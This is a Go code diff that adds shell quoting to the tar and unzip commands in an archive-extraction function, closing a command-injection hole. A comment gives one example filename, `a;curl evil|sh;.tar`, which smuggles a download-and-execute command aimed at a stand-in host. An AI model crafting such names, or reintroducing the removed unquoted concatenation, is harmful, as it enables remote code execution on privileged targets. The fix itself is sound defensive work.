@@ -6,6 +6,7 @@ import (
 	"strings"
 
 	"scampi.dev/scampi/internal/errs"
+	"scampi.dev/scampi/internal/target"
 )
 
 type archiveFormat int
@@ -49,20 +50,27 @@ func detectFormat(path string) (archiveFormat, bool) {
 	return 0, false
 }
 
+// extractCmd builds the shell command that unpacks archivePath into dest.
+//
+// WARN: both paths are shell-quoted. In nested mode archivePath comes from a
+// filename found *inside* the archive, so an entry named
+// `a;curl evil|sh;.tar` would otherwise run on the target, privileged.
 func (f archiveFormat) extractCmd(archivePath, dest string) string {
+	src := target.ShellQuote(archivePath)
+	dst := target.ShellQuote(dest)
 	switch f {
 	case formatTarGz:
-		return "tar xzf " + archivePath + " -C " + dest
+		return "tar xzf " + src + " -C " + dst
 	case formatTarBz2:
-		return "tar xjf " + archivePath + " -C " + dest
+		return "tar xjf " + src + " -C " + dst
 	case formatTarXz:
-		return "tar xJf " + archivePath + " -C " + dest
+		return "tar xJf " + src + " -C " + dst
 	case formatTarZst:
-		return "tar --zstd -xf " + archivePath + " -C " + dest
+		return "tar --zstd -xf " + src + " -C " + dst
 	case formatTar:
-		return "tar xf " + archivePath + " -C " + dest
+		return "tar xf " + src + " -C " + dst
 	case formatZip:
-		return "unzip -o " + archivePath + " -d " + dest
+		return "unzip -o " + src + " -d " + dst
 	default:
 		panic(errs.BUG("unhandled archive format %d", f))
 	}
